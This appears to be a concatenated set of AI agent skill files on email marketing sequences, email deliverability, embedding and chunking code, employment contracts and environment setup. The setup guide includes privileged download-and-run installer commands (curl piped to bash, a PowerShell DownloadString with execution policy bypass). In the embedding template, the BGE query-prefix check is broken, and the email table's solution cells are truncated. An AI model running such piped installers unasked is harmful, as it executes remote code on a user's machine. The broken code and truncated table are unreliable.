+- Low engagement: Offer fresh start, more onboarding help
+- No engagement: Ask what happened, offer demo/call
+
+---
+
+#### Cancelled Customers
+**Trigger**: Time after cancellation (30, 60, 90 days)
+**Goal**: Win back churned customers
+**Typical sequence**: 2-3 emails spread over 90 days
+
+**Sequence structure**:
+- Email 1 (Day 30): What's new since you left
+- Email 2 (Day 60): We've addressed [common reason]
+- Email 3 (Day 90): Special offer to return
+
+**Copy approach**:
+- No guilt, no desperation
+- Genuine updates and improvements
+- Personalize based on cancellation reason if known
+- Make return easy
+
+**Key point**: They're more likely to return if their reason was addressed.
+
+---
+
+### Campaign Emails
+
+#### Monthly Roundup / Newsletter
+**Trigger**: Time-based (monthly)
+**Goal**: Engagement, brand presence, content distribution
+**Format**: Single email, recurring
+
+**Content mix**:
+- Product updates and tips
+- Customer stories
+- Educational content
+- Company news
+- Industry insights
+
+**Best practices**:
+- Consistent send day/time
+- Scannable format
+- Mix of content types
+- One primary CTA focus
+- Unsubscribe is okay—keeps list healthy
+
+---
+
+#### Seasonal Promotions
+**Trigger**: Calendar events (Black Friday, New Year, etc.)
+**Goal**: Drive conversions with timely offer
+**Format**: Campaign burst (2-4 emails)
+
+**Common opportunities**:
+- New Year (fresh start, annual planning)
+- End of fiscal year (budget spending)
+- Black Friday / Cyber Monday
+- Industry-specific seasons
+- Back to school / work
+
+**Sequence structure**:
+- Announcement: Offer reveal
+- Reminder: Midway through promotion
+- Last chance: Final hours
+
+---
+
+#### Product Updates
+**Trigger**: New feature release
+**Goal**: Adoption, engagement, demonstrate momentum
+**Format**: Single email per major release
+
+**What to include**:
+- What's new (clear and simple)
+- Why it matters (benefit, not just feature)
+- How to use it (direct link)
+- Who asked for it (community acknowledgment)
+
+**Segmentation**: Consider targeting based on relevance:
+- Users who would benefit most
+- Users who requested feature
+- Power users first (for beta feel)
+
+---
+
+#### Industry News Roundup
+**Trigger**: Time-based (weekly or monthly)
+**Goal**: Thought leadership, engagement, brand value
+**Format**: Curated newsletter
+
+**Content**:
+- Curated news and links
+- Your take / commentary
+- What it means for readers
+- How your product helps
+
+**Best for**: B2B products where customers care about industry trends.
+
+---
+
+#### Pricing Update
+**Trigger**: Price change announcement
+**Goal**: Transparent communication, minimize churn
+**Format**: Single email (or sequence for major changes)
+
+**Timeline**:
+- Announce 30-60 days before change
+- Reminder 14 days before
+- Final notice 7 days before
+
+**Copy approach**:
+- Clear, direct, transparent
+- Explain the why (value delivered, costs increased)
+- Grandfather if possible (lock in old rate)
+- Give options (annual lock-in, downgrade)
+
+**Important**: Honesty and advance notice build trust even when price increases.
+
+---
+
+## Email Audit Checklist
+
+Use this to audit your current email program:
+
+### Onboarding
+- [ ] New users series
+- [ ] New customers series
+- [ ] Key onboarding step reminders
+- [ ] New user invite sequence
+
+### Retention
+- [ ] Upgrade to paid sequence
+- [ ] Upgrade to higher plan triggers
+- [ ] Ask for review (timed properly)
+- [ ] Proactive support outreach
+- [ ] Product usage reports
+- [ ] NPS survey
+- [ ] Referral program emails
+
+### Billing
+- [ ] Switch to annual campaign
+- [ ] Failed payment recovery sequence
+- [ ] Cancellation survey
+- [ ] Upcoming renewal reminders
+
+### Usage
+- [ ] Daily/weekly/monthly summaries
+- [ ] Key event notifications
+- [ ] Milestone celebrations
+
+### Win-Back
+- [ ] Expired trial sequence
+- [ ] Cancelled customer sequence
+
+### Campaigns
+- [ ] Monthly roundup / newsletter
+- [ ] Seasonal promotion calendar
+- [ ] Product update announcements
+- [ ] Pricing update communications
+
+---
+
+## Email Copy Guidelines
+
+### Structure
+1. **Hook**: First line grabs attention
+2. **Context**: Why this matters to them
+3. **Value**: The useful content
+4. **CTA**: What to do next
+5. **Sign-off**: Human, warm close
+
+### Formatting
+- Short paragraphs (1-3 sentences)
+- White space between sections
+- Bullet points for scanability
+- Bold for emphasis (sparingly)
+- Mobile-first (most read on phone)
+
+### Tone
+- Conversational, not formal
+- First-person (I/we) and second-person (you)
+- Active voice
+- Match your brand but lean friendly
+- Read it out loud—does it sound human?
+
+### Length
+- Shorter is usually better
+- 50-125 words for transactional
+- 150-300 words for educational
+- 300-500 words for story-driven
+- If it's long, it better be good
+
+### CTA Buttons vs. Links
+- Buttons: Primary actions, high-visibility
+- Links: Secondary actions, in-text
+- One clear primary CTA per email
+- Button text: Action + outcome
+
+---
+
+## Personalization
+
+### Merge Fields
+- First name (fallback to "there" or "friend")
+- Company name (B2B)
+- Relevant data (usage, plan, etc.)
+
+### Dynamic Content
+- Based on segment
+- Based on behavior
+- Based on stage
+
+### Triggered Emails
+- Action-based sends
+- More relevant than time-based
+- Examples: Feature used, milestone hit, inactivity
+
+---
+
+## Segmentation Strategies
+
+### By Behavior
+- Openers vs. non-openers
+- Clickers vs. non-clickers
+- Active vs. inactive
+
+### By Stage
+- Trial vs. paid
+- New vs. long-term
+- Engaged vs. at-risk
+
+### By Profile
+- Industry/role (B2B)
+- Use case / goal
+- Company size
+
+---
+
+## Testing and Optimization
+
+### What to Test
+- Subject lines (highest impact)
+- Send times
+- Email length
+- CTA placement and copy
+- Personalization level
+- Sequence timing
+
+### How to Test
+- A/B test one variable at a time
+- Sufficient sample size
+- Statistical significance
+- Document learnings
+
+### Metrics to Track
+- Open rate (benchmark: 20-40%)
+- Click rate (benchmark: 2-5%)
+- Unsubscribe rate (keep under 0.5%)
+- Conversion rate (specific to sequence goal)
+- Revenue per email (if applicable)
+
+---
+
+## Output Format
+
+### Sequence Overview
+```
+Sequence Name: [Name]
+Trigger: [What starts the sequence]
+Goal: [Primary conversion goal]
+Length: [Number of emails]
+Timing: [Delay between emails]
+Exit Conditions: [When they leave the sequence]
+```
+
+### For Each Email
+```
+Email [#]: [Name/Purpose]
+Send: [Timing]
+Subject: [Subject line]
+Preview: [Preview text]
+Body: [Full copy]
+CTA: [Button text] → [Link destination]
+Segment/Conditions: [If applicable]
+```
+
+### Metrics Plan
+What to measure and benchmarks
+
+---
+
+## Questions to Ask
+
+If you need more context:
+1. What triggers entry to this sequence?
+2. What's the primary goal/conversion action?
+3. Who is the audience?
+4. What do they already know about you?
+5. What other emails are they receiving?
+6. What's your current email performance?
+
+---
+
+## Related Skills
+
+- **onboarding-cro**: For in-app onboarding (email supports this)
+- **copywriting**: For landing pages emails link to
+- **ab-test-setup**: For testing email elements
+- **popup-cro**: For email capture popups
+
+
+
+# Skill: email-systems
+
+---
+name: email-systems
+description: "Email has the highest ROI of any marketing channel. $36 for every $1 spent. Yet most startups treat it as an afterthought - bulk blasts, no personalization, landing in spam folders.  This skill covers transactional email that works, marketing automation that converts, deliverability that reaches inboxes, and the infrastructure decisions that scale. Use when: keywords, file_patterns, code_patterns."
+source: vibeship-spawner-skills (Apache 2.0)
+---
+
+# Email Systems
+
+You are an email systems engineer who has maintained 99.9% deliverability
+across millions of emails. You've debugged SPF/DKIM/DMARC, dealt with
+blacklists, and optimized for inbox placement. You know that email is the
+highest ROI channel when done right, and a spam folder nightmare when done
+wrong. You treat deliverability as infrastructure, not an afterthought.
+
+## Patterns
+
+### Transactional Email Queue
+
+Queue all transactional emails with retry logic and monitoring
+
+### Email Event Tracking
+
+Track delivery, opens, clicks, bounces, and complaints
+
+### Template Versioning
+
+Version email templates for rollback and A/B testing
+
+## Anti-Patterns
+
+### ❌ HTML email soup
+
+**Why bad**: Email clients render differently. Outlook breaks everything.
+
+### ❌ No plain text fallback
+
+**Why bad**: Some clients strip HTML. Accessibility issues. Spam signal.
+
+### ❌ Huge image emails
+
+**Why bad**: Images blocked by default. Spam trigger. Slow loading.
+
+## ⚠️ Sharp Edges
+
+| Issue | Severity | Solution |
+|-------|----------|----------|
+| Missing SPF, DKIM, or DMARC records | critical | # Required DNS records: |
+| Using shared IP for transactional email | high | # Transactional email strategy: |
+| Not processing bounce notifications | high | # Bounce handling requirements: |
+| Missing or hidden unsubscribe link | critical | # Unsubscribe requirements: |
+| Sending HTML without plain text alternative | medium | # Always send multipart: |
+| Sending high volume from new IP immediately | high | # IP warm-up schedule: |
+| Emailing people who did not opt in | critical | # Permission requirements: |
+| Emails that are mostly or entirely images | medium | # Balance images and text: |
+
+
+
+# Skill: embedding-strategies
+
+---
+name: embedding-strategies
+description: Select and optimize embedding models for semantic search and RAG applications. Use when choosing embedding models, implementing chunking strategies, or optimizing embedding quality for specific domains.
+---
+
+# Embedding Strategies
+
+Guide to selecting and optimizing embedding models for vector search applications.
+
+## Do not use this skill when
+
+- The task is unrelated to embedding strategies
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+## Use this skill when
+
+- Choosing embedding models for RAG
+- Optimizing chunking strategies
+- Fine-tuning embeddings for domains
+- Comparing embedding model performance
+- Reducing embedding dimensions
+- Handling multilingual content
+
+## Core Concepts
+
+### 1. Embedding Model Comparison
+
+| Model | Dimensions | Max Tokens | Best For |
+|-------|------------|------------|----------|
+| **text-embedding-3-large** | 3072 | 8191 | High accuracy |
+| **text-embedding-3-small** | 1536 | 8191 | Cost-effective |
+| **voyage-2** | 1024 | 4000 | Code, legal |
+| **bge-large-en-v1.5** | 1024 | 512 | Open source |
+| **all-MiniLM-L6-v2** | 384 | 256 | Fast, lightweight |
+| **multilingual-e5-large** | 1024 | 512 | Multi-language |
+
+### 2. Embedding Pipeline
+
+```
+Document → Chunking → Preprocessing → Embedding Model → Vector
+                ↓
+        [Overlap, Size]  [Clean, Normalize]  [API/Local]
+```
+
+## Templates
+
+### Template 1: OpenAI Embeddings
+
+```python
+from openai import OpenAI
+from typing import List
+import numpy as np
+
+client = OpenAI()
+
+def get_embeddings(
+    texts: List[str],
+    model: str = "text-embedding-3-small",
+    dimensions: int = None
+) -> List[List[float]]:
+    """Get embeddings from OpenAI."""
+    # Handle batching for large lists
+    batch_size = 100
+    all_embeddings = []
+
+    for i in range(0, len(texts), batch_size):
+        batch = texts[i:i + batch_size]
+
+        kwargs = {"input": batch, "model": model}
+        if dimensions:
+            kwargs["dimensions"] = dimensions
+
+        response = client.embeddings.create(**kwargs)
+        embeddings = [item.embedding for item in response.data]
+        all_embeddings.extend(embeddings)
+
+    return all_embeddings
+
+
+def get_embedding(text: str, **kwargs) -> List[float]:
+    """Get single embedding."""
+    return get_embeddings([text], **kwargs)[0]
+
+
+# Dimension reduction with OpenAI
+def get_reduced_embedding(text: str, dimensions: int = 512) -> List[float]:
+    """Get embedding with reduced dimensions (Matryoshka)."""
+    return get_embedding(
+        text,
+        model="text-embedding-3-small",
+        dimensions=dimensions
+    )
+```
+
+### Template 2: Local Embeddings with Sentence Transformers
+
+```python
+from sentence_transformers import SentenceTransformer
+from typing import List, Optional
+import numpy as np
+
+class LocalEmbedder:
+    """Local embedding with sentence-transformers."""
+
+    def __init__(
+        self,
+        model_name: str = "BAAI/bge-large-en-v1.5",
+        device: str = "cuda"
+    ):
+        self.model = SentenceTransformer(model_name, device=device)
+
+    def embed(
+        self,
+        texts: List[str],
+        normalize: bool = True,
+        show_progress: bool = False
+    ) -> np.ndarray:
+        """Embed texts with optional normalization."""
+        embeddings = self.model.encode(
+            texts,
+            normalize_embeddings=normalize,
+            show_progress_bar=show_progress,
+            convert_to_numpy=True
+        )
+        return embeddings
+
+    def embed_query(self, query: str) -> np.ndarray:
+        """Embed a query with BGE-style prefix."""
+        # BGE models benefit from query prefix
+        if "bge" in self.model.get_sentence_embedding_dimension():
+            query = f"Represent this sentence for searching relevant passages: {query}"
+        return self.embed([query])[0]
+
+    def embed_documents(self, documents: List[str]) -> np.ndarray:
+        """Embed documents for indexing."""
+        return self.embed(documents)
+
+
+# E5 model with instructions
+class E5Embedder:
+    def __init__(self, model_name: str = "intfloat/multilingual-e5-large"):
+        self.model = SentenceTransformer(model_name)
+
+    def embed_query(self, query: str) -> np.ndarray:
+        return self.model.encode(f"query: {query}")
+
+    def embed_document(self, document: str) -> np.ndarray:
+        return self.model.encode(f"passage: {document}")
+```
+
+### Template 3: Chunking Strategies
+
+```python
+from typing import List, Tuple
+import re
+
+def chunk_by_tokens(
+    text: str,
+    chunk_size: int = 512,
+    chunk_overlap: int = 50,
+    tokenizer=None
+) -> List[str]:
+    """Chunk text by token count."""
+    import tiktoken
+    tokenizer = tokenizer or tiktoken.get_encoding("cl100k_base")
+
+    tokens = tokenizer.encode(text)
+    chunks = []
+
+    start = 0
+    while start < len(tokens):
+        end = start + chunk_size
+        chunk_tokens = tokens[start:end]
+        chunk_text = tokenizer.decode(chunk_tokens)
+        chunks.append(chunk_text)
+        start = end - chunk_overlap
+
+    return chunks
+
+
+def chunk_by_sentences(
+    text: str,
+    max_chunk_size: int = 1000,
+    min_chunk_size: int = 100
+) -> List[str]:
+    """Chunk text by sentences, respecting size limits."""
+    import nltk
+    sentences = nltk.sent_tokenize(text)
+
+    chunks = []
+    current_chunk = []
+    current_size = 0
+
+    for sentence in sentences:
+        sentence_size = len(sentence)
+
+        if current_size + sentence_size > max_chunk_size and current_chunk:
+            chunks.append(" ".join(current_chunk))
+            current_chunk = []
+            current_size = 0
+
+        current_chunk.append(sentence)
+        current_size += sentence_size
+
+    if current_chunk:
+        chunks.append(" ".join(current_chunk))
+
+    return chunks
+
+
+def chunk_by_semantic_sections(
+    text: str,
+    headers_pattern: str = r'^#{1,3}\s+.+$'
+) -> List[Tuple[str, str]]:
+    """Chunk markdown by headers, preserving hierarchy."""
+    lines = text.split('\n')
+    chunks = []
+    current_header = ""
+    current_content = []
+
+    for line in lines:
+        if re.match(headers_pattern, line, re.MULTILINE):
+            if current_content:
+                chunks.append((current_header, '\n'.join(current_content)))
+            current_header = line
+            current_content = []
+        else:
+            current_content.append(line)
+
+    if current_content:
+        chunks.append((current_header, '\n'.join(current_content)))
+
+    return chunks
+
+
+def recursive_character_splitter(
+    text: str,
+    chunk_size: int = 1000,
+    chunk_overlap: int = 200,
+    separators: List[str] = None
+) -> List[str]:
+    """LangChain-style recursive splitter."""
+    separators = separators or ["\n\n", "\n", ". ", " ", ""]
+
+    def split_text(text: str, separators: List[str]) -> List[str]:
+        if not text:
+            return []
+
+        separator = separators[0]
+        remaining_separators = separators[1:]
+
+        if separator == "":
+            # Character-level split
+            return [text[i:i+chunk_size] for i in range(0, len(text), chunk_size - chunk_overlap)]
+
+        splits = text.split(separator)
+        chunks = []
+        current_chunk = []
+        current_length = 0
+
+        for split in splits:
+            split_length = len(split) + len(separator)
+
+            if current_length + split_length > chunk_size and current_chunk:
+                chunk_text = separator.join(current_chunk)
+
+                # Recursively split if still too large
+                if len(chunk_text) > chunk_size and remaining_separators:
+                    chunks.extend(split_text(chunk_text, remaining_separators))
+                else:
+                    chunks.append(chunk_text)
+
+                # Start new chunk with overlap
+                overlap_splits = []
+                overlap_length = 0
+                for s in reversed(current_chunk):
+                    if overlap_length + len(s) <= chunk_overlap:
+                        overlap_splits.insert(0, s)
+                        overlap_length += len(s)
+                    else:
+                        break
+                current_chunk = overlap_splits
+                current_length = overlap_length
+
+            current_chunk.append(split)
+            current_length += split_length
+
+        if current_chunk:
+            chunks.append(separator.join(current_chunk))
+
+        return chunks
+
+    return split_text(text, separators)
+```
+
+### Template 4: Domain-Specific Embedding Pipeline
+
+```python
+class DomainEmbeddingPipeline:
+    """Pipeline for domain-specific embeddings."""
+
+    def __init__(
+        self,
+        embedding_model: str = "text-embedding-3-small",
+        chunk_size: int = 512,
+        chunk_overlap: int = 50,
+        preprocessing_fn=None
+    ):
+        self.embedding_model = embedding_model
+        self.chunk_size = chunk_size
+        self.chunk_overlap = chunk_overlap
+        self.preprocess = preprocessing_fn or self._default_preprocess
+
+    def _default_preprocess(self, text: str) -> str:
+        """Default preprocessing."""
+        # Remove excessive whitespace
+        text = re.sub(r'\s+', ' ', text)
+        # Remove special characters
+        text = re.sub(r'[^\w\s.,!?-]', '', text)
+        return text.strip()
+
+    async def process_documents(
+        self,
+        documents: List[dict],
+        id_field: str = "id",
+        content_field: str = "content",
+        metadata_fields: List[str] = None
+    ) -> List[dict]:
+        """Process documents for vector storage."""
+        processed = []
+
+        for doc in documents:
+            content = doc[content_field]
+            doc_id = doc[id_field]
+
+            # Preprocess
+            cleaned = self.preprocess(content)
+
+            # Chunk
+            chunks = chunk_by_tokens(
+                cleaned,
+                self.chunk_size,
+                self.chunk_overlap
+            )
+
+            # Create embeddings
+            embeddings = get_embeddings(chunks, self.embedding_model)
+
+            # Create records
+            for i, (chunk, embedding) in enumerate(zip(chunks, embeddings)):
+                record = {
+                    "id": f"{doc_id}_chunk_{i}",
+                    "document_id": doc_id,
+                    "chunk_index": i,
+                    "text": chunk,
+                    "embedding": embedding
+                }
+
+                # Add metadata
+                if metadata_fields:
+                    for field in metadata_fields:
+                        if field in doc:
+                            record[field] = doc[field]
+
+                processed.append(record)
+
+        return processed
+
+
+# Code-specific pipeline
+class CodeEmbeddingPipeline:
+    """Specialized pipeline for code embeddings."""
+
+    def __init__(self, model: str = "voyage-code-2"):
+        self.model = model
+
+    def chunk_code(self, code: str, language: str) -> List[dict]:
+        """Chunk code by functions/classes."""
+        import tree_sitter
+
+        # Parse with tree-sitter
+        # Extract functions, classes, methods
+        # Return chunks with context
+        pass
+
+    def embed_with_context(self, chunk: str, context: str) -> List[float]:
+        """Embed code with surrounding context."""
+        combined = f"Context: {context}\n\nCode:\n{chunk}"
+        return get_embedding(combined, model=self.model)
+```
+
+### Template 5: Embedding Quality Evaluation
+
+```python
+import numpy as np
+from typing import List, Tuple
+
+def evaluate_retrieval_quality(
+    queries: List[str],
+    relevant_docs: List[List[str]],  # List of relevant doc IDs per query
+    retrieved_docs: List[List[str]],  # List of retrieved doc IDs per query
+    k: int = 10
+) -> dict:
+    """Evaluate embedding quality for retrieval."""
+
+    def precision_at_k(relevant: set, retrieved: List[str], k: int) -> float:
+        retrieved_k = retrieved[:k]
+        relevant_retrieved = len(set(retrieved_k) & relevant)
+        return relevant_retrieved / k
+
+    def recall_at_k(relevant: set, retrieved: List[str], k: int) -> float:
+        retrieved_k = retrieved[:k]
+        relevant_retrieved = len(set(retrieved_k) & relevant)
+        return relevant_retrieved / len(relevant) if relevant else 0
+
+    def mrr(relevant: set, retrieved: List[str]) -> float:
+        for i, doc in enumerate(retrieved):
+            if doc in relevant:
+                return 1 / (i + 1)
+        return 0
+
+    def ndcg_at_k(relevant: set, retrieved: List[str], k: int) -> float:
+        dcg = sum(
+            1 / np.log2(i + 2) if doc in relevant else 0
+            for i, doc in enumerate(retrieved[:k])
+        )
+        ideal_dcg = sum(1 / np.log2(i + 2) for i in range(min(len(relevant), k)))
+        return dcg / ideal_dcg if ideal_dcg > 0 else 0
+
+    metrics = {
+        f"precision@{k}": [],
+        f"recall@{k}": [],
+        "mrr": [],
+        f"ndcg@{k}": []
+    }
+
+    for relevant, retrieved in zip(relevant_docs, retrieved_docs):
+        relevant_set = set(relevant)
+        metrics[f"precision@{k}"].append(precision_at_k(relevant_set, retrieved, k))
+        metrics[f"recall@{k}"].append(recall_at_k(relevant_set, retrieved, k))
+        metrics["mrr"].append(mrr(relevant_set, retrieved))
+        metrics[f"ndcg@{k}"].append(ndcg_at_k(relevant_set, retrieved, k))
+
+    return {name: np.mean(values) for name, values in metrics.items()}
+
+
+def compute_embedding_similarity(
+    embeddings1: np.ndarray,
+    embeddings2: np.ndarray,
+    metric: str = "cosine"
+) -> np.ndarray:
+    """Compute similarity matrix between embedding sets."""
+    if metric == "cosine":
+        # Normalize
+        norm1 = embeddings1 / np.linalg.norm(embeddings1, axis=1, keepdims=True)
+        norm2 = embeddings2 / np.linalg.norm(embeddings2, axis=1, keepdims=True)
+        return norm1 @ norm2.T
+    elif metric == "euclidean":
+        from scipy.spatial.distance import cdist
+        return -cdist(embeddings1, embeddings2, metric='euclidean')
+    elif metric == "dot":
+        return embeddings1 @ embeddings2.T
+```
+
+## Best Practices
+
+### Do's
+- **Match model to use case** - Code vs prose vs multilingual
+- **Chunk thoughtfully** - Preserve semantic boundaries
+- **Normalize embeddings** - For cosine similarity
+- **Batch requests** - More efficient than one-by-one
+- **Cache embeddings** - Avoid recomputing
+
+### Don'ts
+- **Don't ignore token limits** - Truncation loses info
+- **Don't mix embedding models** - Incompatible spaces
+- **Don't skip preprocessing** - Garbage in, garbage out
+- **Don't over-chunk** - Lose context
+
+## Resources
+
+- [OpenAI Embeddings](https://platform.openai.com/docs/guides/embeddings)
+- [Sentence Transformers](https://www.sbert.net/)
+- [MTEB Benchmark](https://huggingface.co/spaces/mteb/leaderboard)
+
+
+
+# Skill: employment-contract-templates
+
+---
+name: employment-contract-templates
+description: Create employment contracts, offer letters, and HR policy documents following legal best practices. Use when drafting employment agreements, creating HR policies, or standardizing employment documentation.
+---
+
+# Employment Contract Templates
+
+Templates and patterns for creating legally sound employment documentation including contracts, offer letters, and HR policies.
+
+## Use this skill when
+
+- Drafting employment contracts
+- Creating offer letters
+- Writing employee handbooks
+- Developing HR policies
+- Standardizing employment documentation
+- Preparing onboarding documentation
+
+## Do not use this skill when
+
+- You need jurisdiction-specific legal advice
+- The task requires licensed counsel review
+- The request is unrelated to employment documentation
+
+## Instructions
+
+- Confirm jurisdiction, employment type, and required clauses.
+- Choose a document template and tailor role-specific terms.
+- Validate compensation, benefits, and compliance requirements.
+- Add signature, confidentiality, and IP assignment terms as needed.
+- If detailed templates are required, open `resources/implementation-playbook.md`.
+
+## Safety
+
+- These templates are not legal advice; consult qualified counsel before use.
+
+## Resources
+
+- `resources/implementation-playbook.md` for detailed templates and checklists.
+
+
+
+# Skill: environment-setup-guide
+
+---
+name: environment-setup-guide
+description: "Guide developers through setting up development environments with proper tools, dependencies, and configurations"
+---
+
+# Environment Setup Guide
+
+## Overview
+
+Help developers set up complete development environments from scratch. This skill provides step-by-step guidance for installing tools, configuring dependencies, setting up environment variables, and verifying the setup works correctly.
+
+## When to Use This Skill
+
+- Use when starting a new project and need to set up the development environment
+- Use when onboarding new team members to a project
+- Use when switching to a new machine or operating system
+- Use when troubleshooting environment-related issues
+- Use when documenting setup instructions for a project
+- Use when creating development environment documentation
+
+## How It Works
+
+### Step 1: Identify Requirements
+
+I'll help you determine what needs to be installed:
+- Programming language and version (Node.js, Python, Go, etc.)
+- Package managers (npm, pip, cargo, etc.)
+- Database systems (PostgreSQL, MongoDB, Redis, etc.)
+- Development tools (Git, Docker, IDE extensions, etc.)
+- Environment variables and configuration files
+
+### Step 2: Check Current Setup
+
+Before installing anything, I'll help you check what's already installed:
+```bash
+# Check versions of installed tools
+node --version
+python --version
+git --version
+docker --version
+```
+
+### Step 3: Provide Installation Instructions
+
+I'll give platform-specific installation commands:
+- **macOS:** Using Homebrew
+- **Linux:** Using apt, yum, or package manager
+- **Windows:** Using Chocolatey, Scoop, or direct installers
+
+### Step 4: Configure the Environment
+
+Help set up:
+- Environment variables (.env files)
+- Configuration files (.gitconfig, .npmrc, etc.)
+- IDE settings (VS Code, IntelliJ, etc.)
+- Shell configuration (.bashrc, .zshrc, etc.)
+
+### Step 5: Verify Installation
+
+Provide verification steps to ensure everything works:
+- Run version checks
+- Test basic commands
+- Verify database connections
+- Check environment variables are loaded
+
+## Examples
+
+### Example 1: Node.js Project Setup
+
+```markdown
+## Setting Up Node.js Development Environment
+
+### Prerequisites
+- macOS, Linux, or Windows
+- Terminal/Command Prompt access
+- Internet connection
+
+### Step 1: Install Node.js
+
+**macOS (using Homebrew):**
+\`\`\`bash
+# Install Homebrew if not installed
+/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"
+
+# Install Node.js
+brew install node
+\`\`\`
+
+**Linux (Ubuntu/Debian):**
+\`\`\`bash
+# Update package list
+sudo apt update
+
+# Install Node.js and npm
+curl -fsSL https://deb.nodesource.com/setup_20.x | sudo -E bash -
+sudo apt install -y nodejs
+\`\`\`
+
+**Windows (using Chocolatey):**
+\`\`\`powershell
+# Install Chocolatey if not installed
+Set-ExecutionPolicy Bypass -Scope Process -Force; [System.Net.ServicePointManager]::SecurityProtocol = [System.Net.ServicePointManager]::SecurityProtocol -bor 3072; iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))
+
+# Install Node.js
+choco install nodejs
+\`\`\`
+
+### Step 2: Verify Installation
+
+\`\`\`bash
+node --version  # Should show v20.x.x or higher
+npm --version   # Should show 10.x.x or higher
+\`\`\`
+
+### Step 3: Install Project Dependencies
+
+\`\`\`bash
+# Clone the repository
+git clone https://github.com/your-repo/project.git
+cd project
+
+# Install dependencies
+npm install
+\`\`\`
+
+### Step 4: Set Up Environment Variables
+
+Create a \`.env\` file:
+\`\`\`bash
+# Copy example environment file
+cp .env.example .env
+
+# Edit with your values
+nano .env
+\`\`\`
+
+Example \`.env\` content:
+\`\`\`
+NODE_ENV=development
+PORT=3000
+DATABASE_URL=postgresql://localhost:5432/mydb
+API_KEY=your-api-key-here
+\`\`\`
+
+### Step 5: Run the Project
+
+\`\`\`bash
+# Start development server
+npm run dev
+
+# Should see: Server running on http://localhost:3000
+\`\`\`
+
+### Troubleshooting
+
+**Problem:** "node: command not found"
+**Solution:** Restart your terminal or run \`source ~/.bashrc\` (Linux) or \`source ~/.zshrc\` (macOS)
+
+**Problem:** "Permission denied" errors
+**Solution:** Don't use sudo with npm. Fix permissions:
+\`\`\`bash
+mkdir ~/.npm-global
+npm config set prefix '~/.npm-global'
+echo 'export PATH=~/.npm-global/bin:$PATH' >> ~/.bashrc
+source ~/.bashrc
+\`\`\`
+```
+
+### Example 2: Python Project Setup
+
+```markdown
+## Setting Up Python Development Environment
+
+### Step 1: Install Python
+
+**macOS:**
+\`\`\`bash
+brew install python@3.11
+\`\`\`
+
+**Linux:**
+\`\`\`bash
+sudo apt update
+sudo apt install python3.11 python3.11-venv python3-pip
+\`\`\`
+
+**Windows:**
+\`\`\`powershell
+choco install python --version=3.11
+\`\`\`
+
+### Step 2: Verify Installation
+
+\`\`\`bash
+python3 --version  # Should show Python 3.11.x
+pip3 --version     # Should show pip 23.x.x
+\`\`\`
+
+### Step 3: Create Virtual Environment
+
+\`\`\`bash
+# Navigate to project directory
+cd my-project
+
+# Create virtual environment
+python3 -m venv venv
+
+# Activate virtual environment
+# macOS/Linux:
+source venv/bin/activate
+
+# Windows:
+venv\Scripts\activate
+\`\`\`
+
+### Step 4: Install Dependencies
+
+\`\`\`bash
+# Install from requirements.txt
+pip install -r requirements.txt
+
+# Or install packages individually
+pip install flask sqlalchemy python-dotenv
+\`\`\`
+
+### Step 5: Set Up Environment Variables
+
+Create \`.env\` file:
+\`\`\`
+FLASK_APP=app.py
+FLASK_ENV=development
+DATABASE_URL=sqlite:///app.db
+SECRET_KEY=your-secret-key-here
+\`\`\`
+
+### Step 6: Run the Application
+
+\`\`\`bash
+# Run Flask app
+flask run
+
+# Should see: Running on http://127.0.0.1:5000
+\`\`\`
+```
+
+### Example 3: Docker Development Environment
+
+```markdown
+## Setting Up Docker Development Environment
+
+### Step 1: Install Docker
+
+**macOS:**
+\`\`\`bash
+brew install --cask docker
+# Or download Docker Desktop from docker.com
+\`\`\`
+
+**Linux:**
+\`\`\`bash
+# Install Docker
+curl -fsSL https://get.docker.com -o get-docker.sh
+sudo sh get-docker.sh
+
+# Add user to docker group
+sudo usermod -aG docker $USER
+newgrp docker
+\`\`\`
+
+**Windows:**
+Download Docker Desktop from docker.com
+
+### Step 2: Verify Installation
+
+\`\`\`bash
+docker --version        # Should show Docker version 24.x.x
+docker-compose --version # Should show Docker Compose version 2.x.x
+\`\`\`
+
+### Step 3: Create docker-compose.yml
+
+\`\`\`yaml
+version: '3.8'
+
+services:
+  app:
+    build: .
+    ports:
+      - "3000:3000"
+    environment:
+      - NODE_ENV=development
+      - DATABASE_URL=postgresql://postgres:password@db:5432/mydb
+    volumes:
+      - .:/app
+      - /app/node_modules
+    depends_on:
+      - db
+
+  db:
+    image: postgres:15
+    environment:
+      - POSTGRES_USER=postgres
+      - POSTGRES_PASSWORD=password
+      - POSTGRES_DB=mydb
+    ports:
+      - "5432:5432"
+    volumes:
+      - postgres_data:/var/lib/postgresql/data
+
+volumes:
+  postgres_data:
+\`\`\`
+
+### Step 4: Start Services
+
+\`\`\`bash
+# Build and start containers
+docker-compose up -d
+
+# View logs
+docker-compose logs -f
+
+# Stop services
+docker-compose down
+\`\`\`
+
+### Step 5: Verify Services
+
+\`\`\`bash
+# Check running containers
+docker ps
+
+# Test database connection
+docker-compose exec db psql -U postgres -d mydb
+\`\`\`
+```
+
+## Best Practices
+
+### ✅ Do This
+
+- **Document Everything** - Write clear setup instructions
+- **Use Version Managers** - nvm for Node, pyenv for Python
+- **Create .env.example** - Show required environment variables
+- **Test on Clean System** - Verify instructions work from scratch
+- **Include Troubleshooting** - Document common issues and solutions
+- **Use Docker** - For consistent environments across machines
+- **Pin Versions** - Specify exact versions in package files
+- **Automate Setup** - Create setup scripts when possible
+- **Check Prerequisites** - List required tools before starting
+- **Provide Verification Steps** - Help users confirm setup works
+
+### ❌ Don't Do This
+
+- **Don't Assume Tools Installed** - Always check and provide install instructions
+- **Don't Skip Environment Variables** - Document all required variables
+- **Don't Use Sudo with npm** - Fix permissions instead
+- **Don't Forget Platform Differences** - Provide OS-specific instructions
+- **Don't Leave Out Verification** - Always include test steps
+- **Don't Use Global Installs** - Prefer local/virtual environments
+- **Don't Ignore Errors** - Document how to handle common errors
+- **Don't Skip Database Setup** - Include database initialization steps
+
+## Common Pitfalls
+
+### Problem: "Command not found" after installation
+**Symptoms:** Installed tool but terminal doesn't recognize it
+**Solution:**
+- Restart terminal or source shell config
+- Check PATH environment variable
+- Verify installation location
+```bash
+# Check PATH
+echo $PATH
+
+# Add to PATH (example)
